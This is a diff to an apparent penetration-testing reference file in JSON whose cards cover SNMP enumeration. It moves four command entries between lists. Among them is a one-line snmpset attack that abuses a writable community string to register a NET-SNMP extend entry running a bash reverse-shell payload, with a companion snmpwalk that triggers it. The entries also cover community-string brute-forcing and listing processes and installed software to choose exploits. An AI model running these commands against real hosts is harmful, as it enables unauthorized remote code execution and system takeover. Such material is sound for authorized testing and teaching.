@@ -5694,6 +5694,22 @@
    {
     "cmd": "snmpwalk -v2c -c '<COMMUNITY>' $IP 1.3.6.1.2.1.25.4.2.1.2",
     "explanation": "Running process names, which name the software to attack and sometimes show credentials in a command line"
+   },
+   {
+    "cmd": "snmpset -m +NET-SNMP-EXTEND-MIB -v 2c -c '<COMMUNITY>' $IP 'nsExtendStatus.\"cmd\"' = createAndGo 'nsExtendCommand.\"cmd\"' = /bin/bash 'nsExtendArgs.\"cmd\"' = '-c <REVSHELL>'",
+    "explanation": "The write-community RCE in one statement: register an extend entry whose command is your payload"
+   },
+   {
+    "cmd": "snmpwalk -v2c -c '<COMMUNITY>' $IP 1.3.6.1.4.1.8072.1.3.2",
+    "explanation": "Reading the extend tree is what executes it. Start your listener before this, not after"
+   },
+   {
+    "cmd": "onesixtyone -c /usr/share/doc/onesixtyone/dict.txt $IP",
+    "explanation": "Fastest way to find the community string before any walk. Try public, private, manager, cisco, admin"
+   },
+   {
+    "cmd": "snmpwalk -v2c -c '<COMMUNITY>' $IP 1.3.6.1.2.1.25.6.3.1.2",
+    "explanation": "Installed software, which names the version-specific exploit worth looking up"
    }
   ],
   "expected": "snmpwalk prints OID = TYPE: value lines, or Timeout: No Response when the community is wrong. A read-only snmpset prints Error in packet. Reason: noSuchName or notWritable; a writable one returns the OID you set.",
@@ -5738,24 +5754,6 @@
     "id": "v3-sa-7",
     "title": "SNMP enumeration (161 UDP)",
     "why": "what this card consumes - run it first"
-   }
-  ],
-  "alternatives": [
-   {
-    "cmd": "snmpset -m +NET-SNMP-EXTEND-MIB -v 2c -c '<COMMUNITY>' $IP 'nsExtendStatus.\"cmd\"' = createAndGo 'nsExtendCommand.\"cmd\"' = /bin/bash 'nsExtendArgs.\"cmd\"' = '-c <REVSHELL>'",
-    "explanation": "The write-community RCE in one statement: register an extend entry whose command is your payload"
-   },
-   {
-    "cmd": "snmpwalk -v2c -c '<COMMUNITY>' $IP 1.3.6.1.4.1.8072.1.3.2",
-    "explanation": "Reading the extend tree is what executes it. Start your listener before this, not after"
-   },
-   {
-    "cmd": "onesixtyone -c /usr/share/doc/onesixtyone/dict.txt $IP",
-    "explanation": "Fastest way to find the community string before any walk. Try public, private, manager, cisco, admin"
-   },
-   {
-    "cmd": "snmpwalk -v2c -c '<COMMUNITY>' $IP 1.3.6.1.2.1.25.6.3.1.2",
-    "explanation": "Installed software, which names the version-specific exploit worth looking up"
    }
   ],
   "links": [
